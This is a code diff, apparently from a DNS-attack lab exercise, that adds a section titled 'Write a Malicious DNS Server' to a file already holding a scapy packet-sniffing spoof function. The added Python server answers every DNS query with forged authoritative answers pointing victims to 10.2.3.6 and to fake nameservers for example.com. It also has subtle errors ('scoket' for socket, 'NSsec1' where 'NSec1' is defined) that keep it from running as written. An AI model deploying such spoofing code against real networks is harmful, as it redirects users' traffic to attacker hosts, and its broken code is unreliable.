@@ -122,3 +122,47 @@ def spoof_dns(pkt):
 
 
 pkt = sniff(filter="udp and (src host 10.0.2.7 and dst port 53)", prn=spoof_dns)
+
+
+### Write a Malicious DNS Server
+
+#!/usr/bin/python3
+from scapy.all import *
+from scoket import AF_INET, SOCK_DGRAM, socket
+
+sock = socket(AF_INET, SOCK_DGRAM)
+sock.bind(("0.0.0.0", 1053))
+
+while True:
+    request, addr = sock.recvfrom(4096)
+    DNSreq = DNS(request)
+    query = DNSreq.qd.qname
+    print(query.decode("ascii"))
+
+    Anssec = DNSRR(
+        rrname=DNSreq.qd.qname, type="A", rdata="10.2.3.6", ttl=259200
+    )  # Answer Section
+    NSec1 = DNSRR(
+        rrname="example.com", type="NS", rdata="ns1.example.com", ttl=259200
+    )  # Authority Section = to tell the client what the nameserver is
+    NSec2 = DNSRR(rrname="example.com", type="NS", rdata="ns2.example.com", ttl=259200)
+    Addsec1 = DNSRR(
+        rrname="ns1.example.com", type="A", rdata="10.2.3.1", ttl=259200
+    )  # Additional Section
+    Addsec2 = DNSRR(rrname="ns2.example.com", type="A", rdata="10.2.3.1", ttl=259200)
+    DNSpkt = DNS(
+        id=DNSreq.id,
+        aa=1,
+        rd=0,
+        qr=1,
+        qdcount=1,
+        ancount=1,
+        nscount=2,
+        arcount=2,
+        qd=DNSreq.qd,
+        an=Anssec,
+        ns=NSsec1 / NSsec2,
+        ar=Addsec1 / Addsec2,
+    )
+    print(repr(DNSpkt))
+    sock.sendto(bytes(DNSpkt), addr)
